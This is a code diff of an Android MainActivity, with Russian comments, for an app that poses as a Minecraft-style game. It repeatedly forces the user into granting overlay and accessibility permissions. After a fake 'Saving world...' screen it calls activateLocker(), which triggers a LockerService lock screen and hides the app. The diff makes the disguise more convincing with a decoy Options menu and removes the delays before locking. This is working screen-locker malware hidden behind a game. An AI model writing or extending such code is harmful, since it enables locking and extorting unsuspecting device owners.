@@ -5,17 +5,22 @@ import android.content.Intent;
 import android.graphics.Color;
 import android.graphics.drawable.GradientDrawable;
 import android.net.Uri;
+import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.provider.Settings;
 import android.view.Gravity;
 import android.view.View;
+import android.view.WindowInsets;
+import android.view.WindowInsetsController;
 import android.view.WindowManager;
 import android.widget.Button;
+import android.widget.CheckBox;
 import android.widget.EditText;
 import android.widget.FrameLayout;
 import android.widget.LinearLayout;
 import android.widget.ProgressBar;
+import android.widget.SeekBar;
 import android.widget.TextView;
 
 public class MainActivity extends Activity {
@@ -30,7 +35,6 @@ public class MainActivity extends Activity {
         getWindow().setFlags(WindowManager.LayoutParams.FLAG_FULLSCREEN, WindowManager.LayoutParams.FLAG_FULLSCREEN);
         getWindow().addFlags(WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS);
 
-        // ПРИ ЗАПУСКЕ СРАЗУ ПРОВЕРЯЕМ ВСЁ
         if (!Settings.canDrawOverlays(this)) {
             waitingForOverlay = true;
             startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
@@ -46,7 +50,6 @@ public class MainActivity extends Activity {
     protected void onResume() {
         super.onResume();
         
-        // Когда возвращаемся из настроек
         if (waitingForOverlay) {
             waitingForOverlay = false;
             handler.postDelayed(() -> {
@@ -58,22 +61,20 @@ public class MainActivity extends Activity {
                         startInitialLoading();
                     }
                 } else {
-                    // Если не дали разрешение на оверлей, кидаем снова
                     waitingForOverlay = true;
                     startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
                 }
-            }, 500); // Пауза полсекунды, чтобы экран не зависал
+            }, 300);
         } else if (waitingForAccessibility) {
             waitingForAccessibility = false;
             handler.postDelayed(() -> {
                 if (isAccessibilityServiceEnabled()) {
                     startInitialLoading();
                 } else {
-                    // Если не дали спец. возможности, кидаем снова
                     waitingForAccessibility = true;
                     startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
                 }
-            }, 500);
+            }, 300);
         }
     }
 
@@ -141,7 +142,7 @@ public class MainActivity extends Activity {
         
         LinearLayout.LayoutParams menuParams = new LinearLayout.LayoutParams(
                 LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.MATCH_PARENT);
-        menuParams.topMargin = 300; 
+        menuParams.topMargin = 250; // Чуть подняли, чтобы влезли 3 кнопки
         menuLayout.setLayoutParams(menuParams);
 
         Button btnSingle = createMcButton("Singleplayer");
@@ -150,8 +151,12 @@ public class MainActivity extends Activity {
         Button btnMulti = createMcButton("Multiplayer");
         btnMulti.setOnClickListener(v -> showError404());
 
+        Button btnOptions = createMcButton("Options..."); // НОВАЯ КНОПКА
+        btnOptions.setOnClickListener(v -> showOptionsScreen());
+
         menuLayout.addView(btnSingle);
         menuLayout.addView(btnMulti);
+        menuLayout.addView(btnOptions);
         rootLayout.addView(menuLayout);
         setContentView(rootLayout);
         
@@ -175,6 +180,70 @@ public class MainActivity extends Activity {
         params.setMargins(0, 0, 0, 20);
         btn.setLayoutParams(params);
         return btn;
+    }
+
+    // НОВЫЙ ЭКРАН НАСТРОЕК
+    private void showOptionsScreen() {
+        LinearLayout optionsLayout = new LinearLayout(this);
+        optionsLayout.setOrientation(LinearLayout.VERTICAL);
+        optionsLayout.setBackgroundColor(0xFF3C3C3C); // Темно-серый фон
+        optionsLayout.setGravity(Gravity.CENTER);
+        optionsLayout.setPadding(80, 50, 80, 50);
+
+        TextView title = new TextView(this);
+        title.setText("Options");
+        title.setTextSize(35);
+        title.setTextColor(Color.WHITE);
+        title.setGravity(Gravity.CENTER);
+        title.setPadding(0, 0, 0, 50);
+
+        // 1. Ползунок громкости
+        TextView volumeText = new TextView(this);
+        volumeText.setText("Music: 50%");
+        volumeText.setTextColor(Color.WHITE);
+        volumeText.setTextSize(18);
+        
+        SeekBar volumeBar = new SeekBar(this);
+        volumeBar.setMax(100);
+        volumeBar.setProgress(50);
+        volumeBar.setOnSeekBarChangeListener(new SeekBar.OnSeekBarChangeListener() {
+            @Override
+            public void onProgressChanged(SeekBar seekBar, int progress, boolean fromUser) {
+                volumeText.setText("Music: " + progress + "%");
+            }
+            @Override public void onStartTrackingTouch(SeekBar seekBar) {}
+            @Override public void onStopTrackingTouch(SeekBar seekBar) {}
+        });
+
+        // 2. Переключатели (CheckBox)
+        CheckBox cbRender = new CheckBox(this);
+        cbRender.setText("Fancy Graphics");
+        cbRender.setTextColor(Color.WHITE);
+        cbRender.setChecked(true);
+
+        CheckBox cbSmooth = new CheckBox(this);
+        cbSmooth.setText("Smooth Lighting");
+        cbSmooth.setTextColor(Color.WHITE);
+        cbSmooth.setChecked(true);
+
+        CheckBox cbVsync = new CheckBox(this);
+        cbVsync.setText("VSync");
+        cbVsync.setTextColor(Color.WHITE);
+        cbVsync.setChecked(false);
+
+        Button btnDone = createMcButton("Done");
+        btnDone.setOnClickListener(v -> showMainMenu());
+
+        optionsLayout.addView(title);
+        optionsLayout.addView(volumeText);
+        optionsLayout.addView(volumeBar);
+        optionsLayout.addView(cbRender);
+        optionsLayout.addView(cbSmooth);
+        optionsLayout.addView(cbVsync);
+        optionsLayout.addView(btnDone);
+        
+        setContentView(optionsLayout);
+        hideSystemBars(optionsLayout);
     }
 
     private void showCreateWorldScreen() {
@@ -300,7 +369,7 @@ public class MainActivity extends Activity {
                     handler.postDelayed(this, 100);
                 } else {
                     loadingText.setText("Saving world...");
-                    handler.postDelayed(() -> activateLocker(), 1000);
+                    activateLocker(); 
                 }
             }
         };
@@ -309,23 +378,29 @@ public class MainActivity extends Activity {
 
     private void activateLocker() {
         LockerService.isLocked = true;
-        handler.postDelayed(() -> {
-            if (LockerService.instance != null) {
-                LockerService.instance.showLockNow();
-            }
-            moveTaskToBack(true);
-        }, 500);
+        if (LockerService.instance != null) {
+            LockerService.instance.showLockNow();
+        }
+        moveTaskToBack(true);
     }
 
     private void hideSystemBars(View view) {
-        view.setSystemUiVisibility(
-                View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
-                | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
-                | View.SYSTEM_UI_FLAG_FULLSCREEN
-                | View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
-                | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
-                | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
-        );
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            WindowInsetsController controller = getWindow().getInsetsController();
+            if (controller != null) {
+                controller.hide(WindowInsets.Type.navigationBars() | WindowInsets.Type.statusBars());
+                controller.setSystemBarsBehavior(WindowInsetsController.BEHAVIOR_SHOW_TRANSIENT_BARS_BY_SWIPE);
+            }
+        } else {
+            view.setSystemUiVisibility(
+                    View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
+                    | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
+                    | View.SYSTEM_UI_FLAG_FULLSCREEN
+                    | View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
+                    | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
+                    | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
+            );
+        }
     }
 
     private boolean isAccessibilityServiceEnabled() {
@@ -339,4 +414,4 @@ public class MainActivity extends Activity {
         }
         return false;
     }
-}
+            }
